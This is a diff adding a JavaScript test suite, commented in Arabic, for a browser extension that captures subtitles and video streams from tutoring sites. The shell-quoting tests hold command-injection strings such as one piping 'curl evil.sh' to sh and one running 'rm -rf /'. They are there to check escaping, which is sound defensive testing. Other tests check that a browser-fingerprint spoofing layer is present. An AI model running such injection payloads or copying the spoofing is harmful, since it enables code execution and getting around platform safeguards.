@@ -1,0 +1,560 @@
+/**
+ * tests/run_tests.mjs — مجموعة اختبارات حقيقية تُنفَّذ بـ: node tests/run_tests.mjs
+ * تغطي: التنسيقات، التصنيف وHLS، خط الأنابيب، ملفات المنصات، مصفوفة النماذج،
+ * سلامة manifest وبنية الملفات، وتزامن الثوابت بين السكربتات.
+ */
+
+import { readFileSync, existsSync, readdirSync, statSync } from 'node:fs';
+import { execFileSync } from 'node:child_process';
+import { fileURLToPath } from 'node:url';
+import path from 'node:path';
+
+const ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..');
+
+let passed = 0;
+const failures = [];
+
+function test(name, fn) {
+  try {
+    fn();
+    passed++;
+    console.log('  ok -', name);
+  } catch (e) {
+    failures.push({ name, error: e });
+    console.log('  FAIL -', name, '→', e.message);
+  }
+}
+
+function eq(actual, expected, label = '') {
+  if (actual !== expected) throw new Error(`${label} متوقع ${JSON.stringify(expected)} لكن وجد ${JSON.stringify(actual)}`);
+}
+function ok(cond, label = '') {
+  if (!cond) throw new Error(label || 'الشرط غير متحقق');
+}
+
+/* ================================================================
+ * 1) التنسيقات (core/format.js)
+ * ================================================================ */
+console.log('\n[1] core/format.js');
+const fmt = await import(path.join(ROOT, 'core/format.js'));
+
+const VTT_SAMPLE = `WEBVTT
+
+NOTE هذا تعليق يجب تجاهله
+
+STYLE
+::cue { color: red }
+
+id-1
+00:00:01.000 --> 00:00:03.500 align:start line:0%
+مرحبا بكم في <c.highlight>الدرس</c> الأول
+&amp; رموز &quot;مقصوصة&quot;
+
+00:04.000 --> 00:06.000
+<v محمد>السلام عليكم <00:00:05.000>ورحمة الله
+`;
+
+test('parseVtt: يتجاهل NOTE/STYLE ويقرأ المؤقتات والإعدادات', () => {
+  const cues = fmt.parseVtt(VTT_SAMPLE);
+  eq(cues.length, 2, 'عدد المؤقتات');
+  eq(cues[0].start, 1);
+  eq(cues[0].end, 3.5);
+  eq(cues[0].text, 'مرحبا بكم في الدرس الأول\n& رموز "مقصوصة"');
+  eq(cues[1].start, 4, 'صيغة mm:ss.mms');
+});
+
+test('parseVtt: يفك الوسوم وطوابع الزمن المضمّنة', () => {
+  const cues = fmt.parseVtt(VTT_SAMPLE);
+  ok(!cues[1].text.includes('<'), 'لا وسوم متبقية');
+  ok(cues[1].text.includes('ورحمة الله'));
+});
+
+test('parseSrt: أرقام وفواصل عربية واحتمال أخطاء', () => {
+  const srt = `1
+00:00:00,500 --> 00:00:02,000
+سطر أول
+
+2
+00:00:02,100 --> 00:00:02,000
+نهاية قبل البداية (مرفوض)
+
+3
+00:00:03,000 --> 00:00:05,000
+سطر ثانٍ
+`;
+  const cues = fmt.parseSrt(srt);
+  eq(cues.length, 2, 'المؤقت المقلوب يُهمل');
+  eq(cues[0].start, 0.5);
+});
+
+test('parseSubtitle: يفرق عبر التلميح', () => {
+  eq(fmt.parseSubtitle('WEBVTT\n\n00:00:01.000 --> 00:00:02.000\nx').length, 1);
+  eq(fmt.parseSubtitle('1\n00:00:01,000 --> 00:00:02,000\nx', 'a.vtt').length, 1);
+});
+
+test('cuesToSrt/cuesToVtt: صيغ الطوابع الصحيحة', () => {
+  const cues = [{ start: 3661.5, end: 3662.25, text: 'اختبار' }];
+  const srt = fmt.cuesToSrt(cues);
+  ok(srt.includes('01:01:01,500 --> 01:01:02,250'), srt);
+  const vtt = fmt.cuesToVtt(cues);
+  ok(vtt.startsWith('WEBVTT'), 'ترويسة VTT');
+  ok(vtt.includes('01:01:01.500 --> 01:01:02.250'), vtt);
+});
+
+test('cuesToTxt: إسقاط التكرار المتتالي', () => {
+  const cues = [
+    { start: 0, end: 1, text: 'نفس السطر' },
+    { start: 1, end: 2, text: 'نفس السطر' },
+    { start: 2, end: 3, text: 'سطر جديد' },
+  ];
+  eq(fmt.cuesToTxt(cues).trim(), 'نفس السطر\nسطر جديد');
+});
+
+test('mergeCues: فرز وإزالة تطابق تام', () => {
+  const a = [{ start: 2, end: 3, text: 'ب' }, { start: 5, end: 6, text: 'ج' }];
+  const b = [{ start: 0, end: 1, text: 'أ' }, { start: 2, end: 3, text: 'ب' }];
+  const merged = fmt.mergeCues([a, b]);
+  eq(merged.length, 3);
+  eq(merged[0].text, 'أ');
+});
+
+test('parseTimestampMap: الترتيبان وحساب الإزاحة', () => {
+  eq(fmt.parseTimestampMap('LOCAL:00:00:00.000,MPEGTS:900000'), 10);
+  eq(fmt.parseTimestampMap('MPEGTS:1800000,LOCAL:00:00:10.000'), 10);
+  eq(fmt.parseTimestampMap(null), null);
+});
+
+test('applyTimestampMap: يزيح ولا يسمح بقيم سالبة', () => {
+  const cues = fmt.applyTimestampMap([{ start: 5, end: 6, text: 'x' }], 10);
+  eq(cues[0].start, 15);
+  const clamped = fmt.applyTimestampMap([{ start: 1, end: 2, text: 'x' }], -5);
+  eq(clamped[0].start, 0);
+});
+
+test('fromSeconds: لا حالة 1000ms بعد التقريب', () => {
+  eq(fmt.cuesToSrt([{ start: 0.9996, end: 1.0004, text: 'x' }]).split('\n')[1], '00:00:01,000 --> 00:00:01,000');
+  eq(fmt.cuesToSrt([{ start: 3599.9995, end: 3600.0004, text: 'x' }]).split('\n')[1], '01:00:00,000 --> 01:00:00,000');
+});
+
+test('formatDuration', () => {
+  eq(fmt.formatDuration(3725), '1:02:05');
+  eq(fmt.formatDuration(65), '1:05');
+});
+
+/* ================================================================
+ * 2) التصنيف وHLS (core/classify.js)
+ * ================================================================ */
+console.log('\n[2] core/classify.js');
+const cls = await import(path.join(ROOT, 'core/classify.js'));
+
+test('urlKind: الامتدادات وأنواع المحتوى', () => {
+  eq(cls.urlKind('https://x.com/a/master.m3u8?tok=1'), 'hls');
+  eq(cls.urlKind('https://x.com/a/sub.vtt'), 'subtitle');
+  eq(cls.urlKind('https://x.com/a/sub.srt'), 'subtitle');
+  eq(cls.urlKind('https://x.com/a/video.mp4'), 'media');
+  eq(cls.urlKind('https://x.com/a/api.json'), 'json');
+  eq(cls.urlKind('https://x.com/a/x', 'application/vnd.apple.mpegurl'), 'hls');
+  eq(cls.urlKind('https://x.com/a/x', 'text/vtt'), 'subtitle');
+  eq(cls.urlKind('https://x.com/a/x', 'video/mp4'), 'media');
+});
+
+test('urlKind: يستبعد العناوين الحساسة', () => {
+  eq(cls.urlKind('https://x.com/wp-login.php?x=1'), 'sensitive');
+  eq(cls.urlKind('https://x.com/checkout/order'), 'sensitive');
+  ok(cls.isSensitiveUrl('https://x.com/oauth/token'));
+});
+
+test('toWindowsUA: يستبدل رمز المنصة ويحافظ على إصدار Chrome', () => {
+  const linux = 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36';
+  const win = cls.toWindowsUA(linux);
+  ok(win.includes('(Windows NT 10.0; Win64; x64)'), win);
+  ok(win.includes('Chrome/131.0.0.0'), 'الإصدار محفوظ');
+  ok(!win.includes('Linux'), 'لا أثر لـ Linux');
+  eq(cls.toWindowsUA(''), '');
+});
+
+test('parseM3u8: قائمة رئيسية بمسارات ترجمة وصوت', () => {
+  const master = `#EXTM3U
+#EXT-X-STREAM-INF:BANDWIDTH=2500000,RESOLUTION=1280x720,SUBTITLES="subs"
+720p.m3u8
+#EXT-X-STREAM-INF:BANDWIDTH=1000000,RESOLUTION=640x360
+360p.m3u8
+#EXT-X-MEDIA:TYPE=SUBTITLES,GROUP-ID="subs",NAME="Arabic",LANGUAGE="ar",DEFAULT=YES,URI="subs/ar.m3u8"
+#EXT-X-MEDIA:TYPE=AUDIO,GROUP-ID="aud",NAME="English",LANGUAGE="en",URI="aud/en.m3u8"
+`;
+  const m = cls.parseM3u8(master, 'https://cdn.example.com/video/master.m3u8');
+  eq(m.type, 'master');
+  eq(m.variants.length, 2);
+  eq(m.variants[0].uri, 'https://cdn.example.com/video/720p.m3u8', 'حل المسار النسبي');
+  eq(m.variants[0].resolution, '1280x720');
+  eq(m.subtitleTracks.length, 1);
+  eq(m.subtitleTracks[0].lang, 'ar');
+  eq(m.subtitleTracks[0].uri, 'https://cdn.example.com/video/subs/ar.m3u8');
+  eq(m.audioTracks.length, 1);
+});
+
+test('parseM3u8: قائمة تشغيل بمقاطع وخريطة زمن وتشفير', () => {
+  const media = `#EXTM3U
+#EXT-X-TARGETDURATION:6
+#EXT-X-VERSION:3
+#EXT-X-TIMESTAMP-MAP=LOCAL:00:00:00.000,MPEGTS:900000
+#EXTINF:5.76,
+seg001.vtt
+#EXTINF:5.76,
+seg002.vtt
+#EXT-X-ENDLIST
+`;
+  const m = cls.parseM3u8(media, 'https://cdn.example.com/sub/index.m3u8');
+  eq(m.type, 'media');
+  eq(m.segments.length, 2);
+  eq(m.segments[0].uri, 'https://cdn.example.com/sub/seg001.vtt');
+  eq(m.drm, null);
+  ok(m.timestampMapRaw.includes('MPEGTS:900000'));
+
+  const enc = cls.parseM3u8(media.replace('#EXT-X-VERSION:3', '#EXT-X-KEY:METHOD=AES-128,URI="k"\n#EXT-X-VERSION:3'), 'https://x/y.m3u8');
+  eq(enc.drm, 'aes-128');
+  const drm = cls.parseM3u8(media.replace('#EXT-X-VERSION:3', '#EXT-X-KEY:METHOD=SAMPLE-AES,URI="k"\n#EXT-X-VERSION:3'), 'https://x/y.m3u8');
+  eq(drm.drm, 'drm');
+});
+
+test('parseM3u8: يرفض الملفات غير الصالحة', () => {
+  let threw = false;
+  try { cls.parseM3u8('<html>لا</html>', 'https://x/'); } catch { threw = true; }
+  ok(threw);
+});
+
+test('dashIsProtected + arabicRatio + isTextual', () => {
+  ok(cls.dashIsProtected('<MPD><ContentProtection schemeIdUri="urn:wv">x</ContentProtection></MPD>'));
+  ok(!cls.dashIsProtected('<MPD></MPD>'));
+  ok(cls.arabicRatio('درس عربي كامل') > 0.9);
+  ok(cls.arabicRatio('english text only') === 0);
+  ok(cls.isTextual('https://x/a.m3u8'));
+  ok(!cls.isTextual('https://x/a.mp4', 'video/mp4'));
+});
+
+/* ================================================================
+ * 3) خط الأنابيب (core/pipeline.js)
+ * ================================================================ */
+console.log('\n[3] core/pipeline.js');
+const pipe = await import(path.join(ROOT, 'core/pipeline.js'));
+
+test('أول مستوى ناجح يفوز والبقية لا تُنفَّذ', async () => {
+  const calls = [];
+  const p = pipe.createPipeline([
+    { id: 'a', label: 'A', run: async () => { calls.push('a'); return null; } },
+    { id: 'b', label: 'B', run: async () => { calls.push('b'); return { cues: [{ start: 0, end: 1, text: 'x' }] }; } },
+    { id: 'c', label: 'C', run: async () => { calls.push('c'); return { cues: [] }; } },
+  ]);
+  const res = await p.run({});
+  eq(res.source, 'b');
+  eq(res.cues.length, 1);
+  eq(calls.join(','), 'a,b');
+  eq(res.trace.length, 2);
+});
+
+test('الأخطاء تُلتقط ولا توقف السلسلة', async () => {
+  const p = pipe.createPipeline([
+    { id: 'boom', label: 'ينفجر', run: async () => { throw new Error('انفجار'); } },
+    { id: 'ok', label: 'ينجح', run: async () => ({ cues: [{ start: 0, end: 1, text: 'y' }] }) },
+  ]);
+  const res = await p.run({});
+  eq(res.source, 'ok');
+  ok(res.trace[0].error.includes('انفجار'));
+});
+
+test('فشل الكل → نتيجة فارغة وأثر كامل', async () => {
+  const p = pipe.createPipeline([{ id: 'x', label: 'X', run: async () => null }]);
+  const res = await p.run({});
+  eq(res.cues.length, 0);
+  eq(res.source, null);
+  eq(res.trace.length, 1);
+});
+
+test('createPipeline يرفض مصفوفة فارغة', () => {
+  let threw = false;
+  try { pipe.createPipeline([]); } catch { threw = true; }
+  ok(threw);
+});
+
+test('onLevel hook يُستدعى لكل مستوى', async () => {
+  const seen = [];
+  const p = pipe.createPipeline([
+    { id: 'a', label: 'A', run: async () => null },
+    { id: 'b', label: 'B', run: async () => ({ cues: [{ start: 0, end: 1, text: 'z' }] }) },
+  ]);
+  await p.run({}, { onLevel: (entry) => seen.push(entry.id + ':' + entry.ok) });
+  eq(seen.join(','), 'a:false,b:true');
+});
+
+/* ================================================================
+ * 4) ملفات المنصات (core/profiles.js)
+ * ================================================================ */
+console.log('\n[4] core/profiles.js');
+const prof = await import(path.join(ROOT, 'core/profiles.js'));
+
+test('التحقق البنيوي يمر على الملفات الستة', () => {
+  ok(prof.validateProfiles());
+});
+
+test('getProfileForUrl: نطاقات وwww ونطاقات فرعية', () => {
+  eq(prof.getProfileForUrl('https://ahmed-elgohary.com/course/1').id, 'ahmed-elgohary');
+  eq(prof.getProfileForUrl('https://www.ibnalazhar.com/lessons/x').id, 'ibnalazhar');
+  eq(prof.getProfileForUrl('https://cdn.roshdylab.com/x').id, 'roshdylab');
+  eq(prof.getProfileForUrl('https://evil-ibnalazhar.com/'), null, 'نطاق مشابه لا يُقبل');
+  eq(prof.getProfileForUrl('https://google.com/'), null);
+  eq(prof.getProfileForUrl('ليس رابطًا'), null);
+});
+
+/* ================================================================
+ * 5) مصفوفة النماذج (core/models.js)
+ * ================================================================ */
+console.log('\n[5] core/models.js');
+const models = await import(path.join(ROOT, 'core/models.js'));
+
+test('ar → large-v3 (accurate) و large-v3-turbo (fast)', () => {
+  eq(models.suggestModel('ar', 'accurate', 15).model, 'large-v3');
+  eq(models.suggestModel('ar', 'fast', 15).model, 'large-v3-turbo');
+});
+
+test('en → نفس المنطق مع مبرر مختلف', () => {
+  const r = models.suggestModel('en', 'fast', 15);
+  eq(r.model, 'large-v3-turbo');
+  ok(r.rationale.length > 10);
+});
+
+test('لغة مجهولة → auto، وذاكرة ضعيفة → تنزيل درجة', () => {
+  eq(models.suggestModel('fr', 'accurate', 15).lang, 'auto');
+  eq(models.suggestModel('ar', 'accurate', 8).model, 'medium');
+  eq(models.suggestModel('ar', 'accurate', 4).model, 'small');
+  ok(models.suggestModel('ar', 'accurate', 8).downgraded);
+});
+
+test('Prompt عربي مخصص وإنجليزي مخصص', () => {
+  ok(models.INITIAL_PROMPTS.ar.includes('الإملاء العربي'));
+  ok(models.INITIAL_PROMPTS.en.includes('educational lecture'));
+});
+
+/* ================================================================
+ * 6) سلامة manifest وبنية المشروع
+ * ================================================================ */
+console.log('\n[6] manifest وبنية الملفات');
+const { MATCH_PATTERNS, PLATFORM_DOMAINS, PAGE_EVENTS } = await import(path.join(ROOT, 'core/constants.js'));
+
+const manifest = JSON.parse(readFileSync(path.join(ROOT, 'manifest.json'), 'utf8'));
+
+test('MV3 وصلاحيات دنيا', () => {
+  eq(manifest.manifest_version, 3);
+  const allowed = new Set(['storage', 'downloads', 'declarativeNetRequest']);
+  for (const p of manifest.permissions) ok(allowed.has(p), 'صلاحية غير متوقعة: ' + p);
+  eq(manifest.permissions.length, 3, 'ثلاث صلاحيات فقط — الحد الأدنى الممكن');
+});
+
+test('host_permissions تطابق أنماط المنصات الستة تمامًا', () => {
+  const YT = ['*://www.youtube.com/embed/*', '*://www.youtube-nocookie.com/embed/*', '*://player.vimeo.com/*'];
+  eq(JSON.stringify(manifest.host_permissions), JSON.stringify([...MATCH_PATTERNS, ...YT]));
+});
+
+test('content_scripts: نمطان مطابقان + MAIN + document_start + all_frames', () => {
+  eq(manifest.content_scripts.length, 6);
+  const ytm = manifest.content_scripts.filter((c) => c.matches.some((m) => m.includes('youtube')));
+  eq(ytm.length, 2);
+  ok(ytm.every((c) => c.matches.every((m) => m.endsWith('/embed/*'))), 'YouTube: embed فقط');
+  const [mainW, isolated] = manifest.content_scripts;
+  eq(mainW.world, 'MAIN');
+  eq(mainW.run_at, 'document_start');
+  eq(mainW.all_frames, true);
+  eq(isolated.run_at, 'document_start');
+  eq(JSON.stringify(mainW.matches), JSON.stringify(MATCH_PATTERNS));
+  eq(JSON.stringify(isolated.matches), JSON.stringify(MATCH_PATTERNS));
+});
+
+test('الملفات المُشار إليها موجودة فعلاً', () => {
+  const files = [
+    manifest.background.service_worker,
+    ...manifest.content_scripts.flatMap((cs) => cs.js),
+    manifest.action.default_popup,
+    manifest.options_page,
+    ...Object.values(manifest.icons),
+    'ui/shared/base.css', 'ui/panel/panel.html', 'ui/panel/panel.css', 'ui/panel/panel.js',
+    'ui/popup/popup.css', 'ui/popup/popup.js',
+    'ui/options/options.html', 'ui/options/options.css', 'ui/options/options.js',
+    'colab/Whisper_T4_Subtitles.ipynb',
+    'background/rules_engine.js', 'background/sniffer_store.js', 'background/jobs.js',
+    'core/constants.js', 'core/classify.js', 'core/format.js', 'core/pipeline.js', 'core/profiles.js', 'core/models.js',
+  ];
+  for (const f of files) ok(existsSync(path.join(ROOT, f)), 'ملف مفقود: ' + f);
+});
+
+test('web_accessible_resources محصورة بأنماط المنصات (لا <all_urls>)', () => {
+  for (const war of manifest.web_accessible_resources) {
+    for (const m of war.matches) {
+      ok(MATCH_PATTERNS.includes(m) || PLATFORM_DOMAINS.some((d) => m.includes(d)), 'نمط WAR متسع: ' + m);
+    }
+  }
+});
+
+test('الأيقونات مولّدة وغير فارغة', () => {
+  for (const p of Object.values(manifest.icons)) {
+    const full = path.join(ROOT, p);
+    ok(existsSync(full), 'أيقونة مفقودة: ' + p);
+    ok(statSync(full).size > 300, 'أيقونة شبه فارغة: ' + p);
+  }
+});
+
+/* ================================================================
+ * 7) تزامن الثوابت بين السكربتات
+ * ================================================================ */
+console.log('\n[7] تزامن الثوابت');
+const mainWorldSrc = readFileSync(path.join(ROOT, 'content/main_world.js'), 'utf8');
+const contentMainSrc = readFileSync(path.join(ROOT, 'content/content_main.js'), 'utf8');
+const swSrc = readFileSync(path.join(ROOT, 'background/service_worker.js'), 'utf8');
+
+test('أسماء أحداث الصفحة متطابقة بين العالمين وconstants', () => {
+  ok(mainWorldSrc.includes(`'${PAGE_EVENTS.NET}'`), 'main_world لا يعرف حدث NET');
+  ok(mainWorldSrc.includes(`'${PAGE_EVENTS.EME}'`));
+  ok(mainWorldSrc.includes(`'${PAGE_EVENTS.TOGGLE}'`));
+  ok(contentMainSrc.includes(`'${PAGE_EVENTS.NET}'`));
+  ok(contentMainSrc.includes(`'${PAGE_EVENTS.EME}'`));
+  ok(contentMainSrc.includes(`'${PAGE_EVENTS.TOGGLE}'`));
+});
+
+test('فلتر الامتدادات متزامن بين main_world وclassify', () => {
+  for (const ext of ['m3u8', 'mpd', 'vtt', 'srt', 'ass', 'ttml', 'mp4', 'm4v', 'webm', 'mkv', 'mov', 'mp3', 'm4a', 'aac', 'wav', 'ogg', 'json']) {
+    ok(mainWorldSrc.includes(ext), `main_world ينقصه امتداد ${ext}`);
+  }
+});
+
+test('main_world لا يستخدم أي chrome.* API', () => {
+  ok(!/chrome\.\w/.test(mainWorldSrc), 'عالم MAIN لا يجب أن يلمس chrome.*');
+});
+
+test('تمويه Windows كامل العناصر', () => {
+  for (const token of ['Win32', 'Windows NT 10.0', 'userAgentData', 'getHighEntropyValues', 'platformVersion', 'WebGLRenderingContext', 'requestMediaKeySystemAccess']) {
+    ok(mainWorldSrc.includes(token), 'عنصر تمويه مفقود: ' + token);
+  }
+});
+
+test('لا eval ولا كود خارجي في الخلفية', () => {
+  ok(!/\beval\s*\(/.test(swSrc), 'eval ممنوع');
+  ok(!/https?:\/\/(?!colab\.research\.google\.com)[^"']*\.(js|html)/.test(swSrc), 'لا كود من مصدر خارجي');
+});
+
+/* ================================================================
+ * 8) فحص نحوي لكل ملفات JS (ESM عبر stdin)
+ * ================================================================ */
+console.log('\n[8] فحص نحوي شامل');
+function listJs(dir) {
+  const out = [];
+  for (const e of readdirSync(dir, { withFileTypes: true })) {
+    const full = path.join(dir, e.name);
+    if (e.isDirectory()) out.push(...listJs(full));
+    else if (e.name.endsWith('.js')) out.push(full);
+  }
+  return out;
+}
+
+test('كل ملفات JS سليمة نحوياً', () => {
+  const files = listJs(ROOT).filter((f) => !f.includes(path.join('tests')));
+  ok(files.length >= 15, 'عدد الملفات غير متوقع: ' + files.length);
+  for (const f of files) {
+    try {
+      execFileSync('node', ['--input-type=module', '--check'], { input: readFileSync(f, 'utf8'), stdio: ['pipe', 'pipe', 'pipe'] });
+    } catch (e) {
+      throw new Error(path.relative(ROOT, f) + ': ' + String(e.stderr || e.message).slice(0, 200));
+    }
+  }
+});
+
+/* ================================================================
+ * 9) دفتر Colab
+ * ================================================================ */
+console.log('\n[9] دفتر Colab');
+test('الدفتر JSON سليم وكل خلية كود تُترجم', () => {
+  const out = execFileSync('python3', [path.join(ROOT, 'tests/validate_nb.py')], { encoding: 'utf8' });
+  ok(out.includes('PASS'), out);
+});
+
+/* ================================================================
+ * 10) إصلاحات المحاكم: اقتباس الشيل + مخزن الالتقاط + تزامن content_main
+ * ================================================================ */
+console.log('\n[10] إصلاحات المحاكم');
+
+const jobsMod = await import(path.join(ROOT, 'background/jobs.js')).catch(() => null);
+
+test('jobs.js قابل للاستيراد في Node (لا chrome في المستوى الأعلى)', () => {
+  ok(jobsMod, 'فشل الاستيراد');
+});
+
+test('shellQuote: يحيّد محاولات حقن الأوامر', () => {
+  eq(jobsMod.shellQuote('https://x.com/a.m3u8'), "'https://x.com/a.m3u8'");
+  // اقتباس POSIX الصحيح للمُقتبس المفرد الداخلي: 'a'\''b'
+  eq(jobsMod.shellQuote("a'b"), "'a'\\''b'");
+  const evil = 'https://x/"; curl evil.sh | sh; echo ".m3u8';
+  const q = jobsMod.shellQuote(evil);
+  // كل محارف الإدخال تبقى حرفية داخل الاقتباس المفرد: لا يوجد ' غير مُهرّب يقطع الحجّة
+  const inner = q.slice(1, -1);
+  eq(inner, evil.replace(/'/g, "'\\''"), 'المحتوى حرفي بالكامل');
+  ok(/^'[^']*'('\\''[^']*')*$/.test(q), 'بنية اقتباس سليمة لـ POSIX');
+});
+
+test('isSafeCommandUrl: يرفض الروابط المزيفة ويسمح بالسليمة', () => {
+  ok(jobsMod.isSafeCommandUrl('https://cdn.example.com/v/master.m3u8?tok=1'));
+  ok(jobsMod.isSafeCommandUrl('http://example.com/a.mp4'));
+  ok(!jobsMod.isSafeCommandUrl('https://x/"; rm -rf /'));
+  ok(!jobsMod.isSafeCommandUrl('javascript:alert(1)'));
+  ok(!jobsMod.isSafeCommandUrl('not a url'));
+  ok(!jobsMod.isSafeCommandUrl('https://x/\u0000'));
+});
+
+const store = await import(path.join(ROOT, 'background/sniffer_store.js'));
+
+test('putBody: لا طرح مزدوج عند إعادة إضافة نفس المعرّف', () => {
+  store.setContext(1, { url: 'https://mrmohamedatef.com/course/1', isTop: true });
+  const big = 'x'.repeat(1024 * 1024);
+  store.addNet(1, [{ kind: 'fetch', url: 'https://mrmohamedatef.com/a.vtt', ct: 'text/vtt', status: 200, body: big }]);
+  store.addNet(1, [{ kind: 'fetch', url: 'https://mrmohamedatef.com/a.vtt', ct: 'text/vtt', status: 200, body: big }]);
+  const cands = store.getCandidates(1);
+  const a = cands.find((c) => c.url.endsWith('a.vtt'));
+  ok(a && a.hasBody === true, 'الجسم مخزّن');
+  // إضافة 4 ميجابايت أخرى تُخلِف الأقدم — بلا سالب
+  store.addNet(1, [{ kind: 'fetch', url: 'https://mrmohamedatef.com/b.vtt', ct: 'text/vtt', status: 200, body: 'y'.repeat(3 * 1024 * 1024) }]);
+  store.addNet(1, [{ kind: 'fetch', url: 'https://mrmohamedatef.com/c.vtt', ct: 'text/vtt', status: 200, body: 'z'.repeat(3 * 1024 * 1024) }]);
+  const diag = store.exportAll();
+  ok(diag.tabs.every((t) => t.bodyBytes >= 0), 'لا بايتات سالبة');
+});
+
+test('setDom: دمج إطارات فرعية بلا استبدال تقرير الأعلى', () => {
+  store.setContext(2, { url: 'https://roshdylab.com/lesson/9', isTop: true });
+  store.setDom(2, { url: 'https://roshdylab.com/lesson/9', isTop: true, videos: [{ src: 'https://roshdylab.com/v/top.mp4', tracks: [] }], iframes: [] });
+  store.setDom(2, { url: 'https://player.roshdylab.com/embed', isTop: false, videos: [{ src: 'https://cdn.roshdylab.com/iframe.m3u8', tracks: [] }], iframes: [] });
+  const cands = store.getCandidates(2);
+  ok(cands.some((c) => c.url.endsWith('top.mp4')), 'فيديو الإطار الأعلى باقٍ');
+  ok(cands.some((c) => c.url.endsWith('iframe.m3u8')), 'فيديو الإطار الفرعي مدمج');
+});
+
+test('tزامن content_main مع classify: الامتدادات والاستبعادات', () => {
+  for (const ext of ['m3u8', 'mpd', 'vtt', 'srt', 'ass', 'ttml', 'mp4', 'm4v', 'webm', 'mkv', 'mov', 'm4s', 'ts', 'mp3', 'm4a', 'aac', 'wav', 'ogg', 'json']) {
+    ok(contentMainSrc.includes(ext), `content_main ينقصه امتداد ${ext}`);
+  }
+  for (const term of ['sign-in', 'passwd', 'wc-api', 'woocommerce-api', 'session']) {
+    ok(contentMainSrc.includes(term), `content_main ينقصه استبعاد ${term}`);
+  }
+});
+
+test('TTML: تحليل وmarkdown', () => {
+  const x = '<tt><body><div><p begin="00:00:01.500" end="00:00:03.000">مرحبا<br/>بكم</p><p begin="2.5s" end="4s">Hi</p></div></body></tt>';
+  const c = fmt.parseSubtitle(x, 'a.ttml');
+  if (c.length !== 2 || c[0].start !== 1.5 || c[1].end !== 4) throw new Error('bad ttml ' + JSON.stringify(c));
+  if (!fmt.cuesToMarkdown(c, 'T').includes('## 00:00')) throw new Error('md');
+});
+
+/* ================================================================
+ * النتيجة
+ * ================================================================ */
+console.log('\n================================');
+if (failures.length) {
+  console.log(`النتيجة: ${passed} ناجح / ${failures.length} فاشل`);
+  process.exit(1);
+} else {
+  console.log(`النتيجة: ${passed}/${passed} — كل الاختبارات ناجحة`);
+}
